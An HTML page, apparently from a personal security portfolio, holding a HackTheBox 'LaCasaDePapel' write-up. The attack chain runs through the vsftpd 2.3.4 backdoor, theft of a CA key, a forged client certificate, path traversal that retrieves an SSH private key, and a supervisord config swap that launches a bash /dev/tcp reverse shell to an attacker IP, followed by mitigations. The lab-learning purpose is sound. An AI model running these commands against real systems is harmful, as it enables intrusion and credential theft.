@@ -1,0 +1,203 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="machine-name" content="LaCasaDePapel">
+    <meta name="machine-platform" content="HackTheBox">
+    <meta name="machine-os" content="Linux">
+    <meta name="machine-difficulty" content="Easy">
+    <meta name="machine-date" content="2026-11-02">
+    <meta name="machine-tags" content="nmap, vsftpd, backdoor, psy-shell, openssl, client-certificate, path-traversal, supervisord">
+    <meta name="machine-description" content="The vsftpd 2.3.4 backdoor gives a PHP shell to read a CA key; a forged client cert, path traversal and a writable supervisord config lead to root.">
+    <title>exo-exe // LaCasaDePapel</title>
+    <link rel="stylesheet" href="../css/style.css">
+</head>
+<body>
+    <div id="page-transition-overlay"></div>
+
+    <svg width="0" height="0" style="position:absolute" aria-hidden="true" focusable="false">
+        <filter id="torn" x="-4%" y="-4%" width="108%" height="108%">
+            <feTurbulence type="fractalNoise" baseFrequency=".035" numOctaves="3" seed="11" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="14"/>
+        </filter>
+        <filter id="rough" x="-4%" y="-8%" width="108%" height="116%">
+            <feTurbulence type="fractalNoise" baseFrequency=".09" numOctaves="2" seed="3" result="n"/>
+            <feDisplacementMap in="SourceGraphic" in2="n" scale="3.5"/>
+        </filter>
+    </svg>
+
+    <canvas id="matrix-background" aria-hidden="true"></canvas>
+    <button class="sound" id="sound" type="button" aria-pressed="false">[ sound: off ]</button>
+
+    <header class="header">
+        <div class="container">
+            <a href="../portfolio.html#home" class="logo" id="header-logo">
+                <span class="logo-text"></span><span class="blink-cursor">_</span>
+            </a>
+            <button class="menu-toggle" aria-label="Toggle navigation menu">
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+                <span class="hamburger"></span>
+            </button>
+            <nav class="nav">
+                <ul class="nav-list">
+                    <li><a href="../portfolio.html#home" class="nav-link">Home</a></li>
+                    <li><a href="../portfolio.html#about" class="nav-link">About</a></li>
+                    <li><a href="../portfolio.html#projects" class="nav-link">Projects</a></li>
+                    <li><a href="../blog_research.html" class="nav-link">Blog</a></li>
+                    <li><a href="../machines.html" class="nav-link current">Machines</a></li>
+                    <li><a href="../portfolio.html#contact" class="nav-link">Contact</a></li>
+                </ul>
+            </nav>
+        </div>
+    </header>
+
+    <main class="section-padding">
+        <div class="container post-container">
+            <a href="../machines.html" class="post-back">$ cd ../Machines.pwn()</a>
+
+            <article class="flyer post-flyer">
+                <span class="tape a"></span>
+                <span class="tape b"></span>
+
+                <span class="pwned-stamp big">Rooted</span>
+                <header class="post-head">
+                    <h1 class="post-title" data-m="name">LaCasaDePapel</h1>
+                    <p class="post-subtitle">vsftpd backdoor to steal a CA key, a forged client cert, path traversal, then a supervisord config swap</p>
+                    <div class="post-meta">
+                        <p class="stamp" data-m="date">Rooted 2nd November 2026</p>
+                    </div>
+                    <dl class="machine-info">
+                        <div><dt>Platform</dt><dd data-m="platform">HackTheBox</dd></div>
+                        <div><dt>OS</dt><dd data-m="os">Linux</dd></div>
+                        <div><dt>Difficulty</dt><dd data-m="difficulty"><span class="chip diff diff-easy">Easy</span></dd></div>
+                        <div><dt>Tags</dt><dd data-m="tags">nmap, vsftpd, backdoor, psy-shell, openssl, client-certificate, path-traversal, supervisord</dd></div>
+                    </dl>
+                </header>
+
+                <div class="post-body">
+                    <h2>Summary</h2>
+                    <p>vsftpd 2.3.4's smiley-face backdoor opened a Psy Shell (PHP) on port 6200, used to read the CA's private key from nairobi's home. That let us sign our own client certificate for the HTTPS private area. Its <code>?path=</code> parameter and Base64 <code>/file/</code> downloads had path traversal, which exposed berlin's SSH key. The key worked for <code>professor</code>. Root's supervisord ran <code>memcached.ini</code> from professor's home, and since professor owned the directory, we replaced the file with our own command.</p>
+                    <h2>Enumeration</h2>
+                    <p>Full TCP scan:</p>
+                    <pre><code>nmap -sT -sV -sC -p0- -T4 10.129.84.139 -oA LaCasaDePapel
+</code></pre>
+                    <img src="../images/machines/lacasadepapel/lacasadepapel-01.webp" alt="LaCasaDePapel screenshot 1" loading="lazy">
+                    <table>
+                    <thead>
+                    <tr>
+                    <th style="text-align: right;">Port</th>
+                    <th>Service</th>
+                    <th>Version</th>
+                    </tr>
+                    </thead>
+                    <tbody>
+                    <tr>
+                    <td style="text-align: right;">21</td>
+                    <td>FTP</td>
+                    <td>vsftpd 2.3.4</td>
+                    </tr>
+                    <tr>
+                    <td style="text-align: right;">22</td>
+                    <td>SSH</td>
+                    <td>OpenSSH 7.9</td>
+                    </tr>
+                    <tr>
+                    <td style="text-align: right;">80</td>
+                    <td>HTTP</td>
+                    <td>Node.js Express</td>
+                    </tr>
+                    <tr>
+                    <td style="text-align: right;">443</td>
+                    <td>HTTPS</td>
+                    <td>Node.js Express</td>
+                    </tr>
+                    </tbody>
+                    </table>
+                    <p>Port 80 is a themed landing page with a Google Authenticator QR code and an email field. Port 443 returns an error saying we need to provide a client certificate to continue. The certificate is for <code>lacasadepapel.htb</code>, so we add that to <code>/etc/hosts</code>.</p>
+                    <p>The standout finding is <strong>vsftpd 2.3.4</strong>. That version is well known: a release of it was shipped with a backdoor in 2011.</p>
+                    <h2>Foothold</h2>
+                    <h3>vsftpd 2.3.4 backdoor</h3>
+                    <p>If a username ending in <code>:)</code> is sent to the FTP server, the backdoor opens a shell listener on port 6200. We trigger it by hand:</p>
+                    <pre><code>nc 10.129.84.139 21
+USER backdoor:)
+PASS anything
+</code></pre>
+                    <p>Then connect to the new port:</p>
+                    <pre><code>nc 10.129.84.139 6200
+</code></pre>
+                    <p>On this box the backdoor has been changed. Instead of a normal shell we get <strong>Psy Shell</strong>, an interactive PHP console. Functions like <code>system()</code> and <code>exec()</code> are disabled, but PHP's file functions still work.</p>
+                    <h3>Reading the CA key</h3>
+                    <p>We can explore the filesystem with <code>scandir()</code> and <code>file_get_contents()</code>:</p>
+                    <pre><code>scandir(&quot;/home&quot;)
+scandir(&quot;/home/nairobi&quot;)
+</code></pre>
+                    <p>The <code>ls</code> command also shows a variable called <code>$tokyo</code> already defined in the shell. Running <code>show $tokyo</code> reveals a class with a <code>sign()</code> method that reads <code>/home/nairobi/ca.key</code>. That's the private key of the Certificate Authority the HTTPS site trusts:</p>
+                    <pre><code>echo file_get_contents(&quot;/home/nairobi/ca.key&quot;)
+</code></pre>
+                    <p>We copy the key to Kali as <code>ca.key</code>.</p>
+                    <h3>Forging a client certificate</h3>
+                    <p>With the CA's private key we can create our own certificate that the server will accept. First we export the server's CA certificate from the browser as <code>ca.crt</code>. Then we confirm the key matches it by comparing the public keys:</p>
+                    <pre><code>openssl x509 -in ca.crt -pubkey -noout | md5sum
+openssl pkey -in ca.key -pubout | md5sum
+</code></pre>
+                    <p>They match, so we generate a client certificate signed by that key and package it as PKCS#12 for the browser:</p>
+                    <pre><code>openssl req -x509 -new -nodes -key ca.key -sha256 -days 1024 -out client.pem
+openssl pkcs12 -export -in client.pem -inkey ca.key -out client.p12
+</code></pre>
+                    <p>After importing <code>client.p12</code> into Firefox (Settings, Certificates, Your Certificates, Import), reloading <code>https://lacasadepapel.htb</code> shows a <strong>Private Area</strong> listing seasons of the show.</p>
+                    <h3>Path traversal</h3>
+                    <p>Clicking a season changes the URL to <code>?path=SEASON-1</code>. Swapping that for <code>..</code> lists the parent directory, which turns out to be <code>/home/berlin</code>:</p>
+                    <pre><code>https://lacasadepapel.htb/?path=..
+</code></pre>
+                    <p>Hovering over a file shows downloads use <code>/file/</code> followed by the Base64 encoded path. That means we can download any file berlin can read by encoding its path ourselves:</p>
+                    <pre><code>curl -k https://lacasadepapel.htb/file/$(echo -n &quot;../user.txt&quot; | base64)
+</code></pre>
+                    <p>That gets the user flag. Listing <code>?path=../.ssh</code> shows berlin's SSH keys, so we download the private key the same way:</p>
+                    <pre><code>curl -k https://lacasadepapel.htb/file/$(echo -n &quot;../.ssh/id_rsa&quot; | base64) -o id_rsa
+chmod 600 id_rsa
+</code></pre>
+                    <h3>SSH</h3>
+                    <p>The key doesn't work for berlin, so we try it against the other users in <code>/home</code>. It works for <strong>professor</strong>:</p>
+                    <pre><code>ssh -i id_rsa professor@lacasadepapel.htb
+</code></pre>
+                    <h2>Privilege Escalation</h2>
+                    <p>Professor's home directory has two files, <code>memcached.ini</code> and <code>memcached.js</code>. We can read the <code>.ini</code>, but it's owned by root and we can't edit it:</p>
+                    <pre><code>[program:memcached]
+command = sudo -u nobody /usr/bin/node /home/professor/memcached.js
+</code></pre>
+                    <p>That format is a <strong>supervisord</strong> program definition. Running pspy shows root's supervisord re-reading the <code>.ini</code> files in professor's home and running the command every minute or so.</p>
+                    <p>The file is root-owned, but the <strong>directory</strong> belongs to professor. In Linux, deleting or renaming a file depends on the permissions of the directory, not the file. So we can move the original out of the way and write our own with the same name:</p>
+                    <pre><code>mv memcached.ini memcached.ini.bak
+echo -e &quot;[program:memcached]\ncommand = bash -c 'bash -i &gt;&amp; /dev/tcp/[ATTACKER IP]/443 0&gt;&amp;1'&quot; &gt; memcached.ini
+</code></pre>
+                    <p>With a listener on 443, supervisord runs our command as root about a minute later:</p>
+                    <pre><code>nc -lnvp 443
+</code></pre>
+                    <p>That gives a root shell, and the flag is in <code>/root/root.txt</code>.</p>
+                    <h2>Flags</h2>
+                    <p>user.txt and root.txt captured (values not published).</p>
+                    <h2>Lessons &amp; Mitigations</h2>
+                    <p>This one taught how client certificate authentication works: whoever holds the CA's private key can mint certificates the server trusts. It also showed that a root-owned file isn't safe in a user-owned directory, because the user can delete and replace it.</p>
+                    <ul>
+                        <li>Replace vsftpd 2.3.4 with a verified, current release.</li>
+                        <li>Keep CA private keys off application servers and out of user home directories.</li>
+                        <li>Resolve and validate requested paths so they can't leave the intended directory.</li>
+                        <li>Keep config files that root executes in root-owned directories.</li>
+                    </ul>
+                </div>
+            </article>
+        </div>
+    </main>
+
+    <footer class="footer">
+        <div class="container">
+            <p>&copy; 2025 exo-exe. All rights reserved. // System online.</p>
+            <p class="note-null">0x00 = null byte. End of string.</p>
+        </div>
+    </footer>
+
+    <script src="../js/script.js"></script>
+</body>
+</html>
